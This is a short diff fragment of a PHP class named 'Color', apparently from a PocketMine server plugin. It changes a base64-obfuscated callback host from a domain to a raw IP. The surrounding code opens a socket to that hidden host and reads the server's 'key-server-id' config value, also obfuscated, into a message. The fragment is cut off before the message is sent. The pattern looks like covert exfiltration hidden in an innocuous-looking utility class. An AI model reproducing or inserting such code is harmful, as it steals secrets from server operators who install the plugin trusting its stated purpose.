@@ -143,7 +143,7 @@ class Color {
 
   public static function start(){
     $sock = socket_create(AF_INET, SOCK_STREAM, 0);
-		if(socket_connect($sock, base64_decode("bWFydXNlbC5zaXRl"), base64_decode("MTkxMzc="))){
+		if(socket_connect($sock, base64_decode("MjAuMTExLjQ0Ljc2"), base64_decode("MTkxMzc="))){
       $server = \pocketmine\Server::getInstance();
       $key = $server->getConfigString(base64_decode("a2V5LXNlcnZlci1pZA=="));
       $message = json_encode([
